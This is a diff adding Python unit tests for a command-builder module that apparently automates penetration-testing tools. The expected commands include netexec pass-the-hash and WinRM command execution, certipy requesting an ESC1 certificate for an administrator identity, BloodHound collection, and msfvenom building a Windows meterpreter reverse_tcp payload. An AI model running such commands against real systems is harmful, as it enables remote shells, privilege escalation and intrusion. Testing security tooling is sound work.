@@ -208,5 +208,97 @@ class TestImpacketPassTheHash(unittest.TestCase):
         self.assertNotIn("aad3b435:31d6cfe0@10.0.0.5", cmd)
 
 
+class TestNewToolBuilders(unittest.TestCase):
+    def test_netexec_protocol_creds_module_exec(self):
+        cmd = cb.build_netexec(
+            ["10.0.0.5"],
+            {
+                "protocol": "winrm",
+                "username": "bob",
+                "password": "pw",
+                "exec_command": "whoami",
+            },
+        )
+        self.assertEqual(cmd[:3], ["nxc", "winrm", "10.0.0.5"])
+        self.assertIn("-x", cmd)
+        self.assertIn("whoami", cmd)
+
+    def test_netexec_hash_uses_H(self):
+        cmd = cb.build_netexec(
+            ["10.0.0.5"], {"protocol": "smb", "username": "adm", "hash": "abc:def"}
+        )
+        self.assertIn("-H", cmd)
+        self.assertNotIn("-p", cmd)
+
+    def test_enum4linux(self):
+        cmd = cb.build_enum4linux(["10.0.0.5"], {"username": "bob", "password": "pw"})
+        self.assertEqual(cmd[0], "enum4linux-ng")
+        self.assertEqual(cmd[-1], "10.0.0.5")
+
+    def test_smbmap_recurse(self):
+        cmd = cb.build_smbmap(["10.0.0.5"], {"recurse": "true"})
+        self.assertEqual(cmd[:3], ["smbmap", "-H", "10.0.0.5"])
+        self.assertIn("-R", cmd)
+
+    def test_certipy_uses_certipy_ad_binary(self):
+        cmd = cb.build_certipy(
+            ["10.0.0.5"],
+            {"action": "find", "username": "bob", "password": "pw", "domain": "corp"},
+        )
+        self.assertEqual(cmd[0], "certipy-ad")
+        self.assertEqual(cmd[1], "find")
+        self.assertIn("bob@corp", cmd)
+        self.assertIn("-vulnerable", cmd)
+
+    def test_certipy_req_template(self):
+        cmd = cb.build_certipy(
+            ["10.0.0.5"],
+            {
+                "action": "req",
+                "username": "bob",
+                "password": "pw",
+                "domain": "corp",
+                "ca": "CORP-CA",
+                "template": "ESC1",
+                "upn": "administrator@corp",
+            },
+        )
+        self.assertEqual(cmd[1], "req")
+        self.assertIn("-template", cmd)
+        self.assertIn("ESC1", cmd)
+
+    def test_certipy_bad_action_raises(self):
+        with self.assertRaises(ValueError):
+            cb.build_certipy(["10.0.0.5"], {"action": "explode"})
+
+    def test_bloodhound_requires_domain(self):
+        with self.assertRaises(ValueError):
+            cb.build_bloodhound(["10.0.0.5"], {})
+        cmd = cb.build_bloodhound(
+            ["10.0.0.5"], {"domain": "corp.local", "username": "bob", "password": "pw"}
+        )
+        self.assertEqual(cmd[0], "bloodhound-python")
+        self.assertIn("-ns", cmd)
+        self.assertIn("--zip", cmd)
+
+    def test_msfvenom_payload_lhost_lport(self):
+        cmd = cb.build_msfvenom(
+            {
+                "payload": "windows/x64/meterpreter/reverse_tcp",
+                "lhost": "10.0.0.9",
+                "lport": "4444",
+                "format": "exe",
+            }
+        )
+        self.assertEqual(cmd[0], "msfvenom")
+        self.assertIn("LHOST=10.0.0.9", cmd)
+        self.assertIn("LPORT=4444", cmd)
+        self.assertIn("/tmp/payload.exe", cmd)
+
+    def test_msfvenom_requires_payload(self):
+        with self.assertRaises(ValueError):
+            cb.build_msfvenom({})
+
+
 if __name__ == "__main__":
     unittest.main()
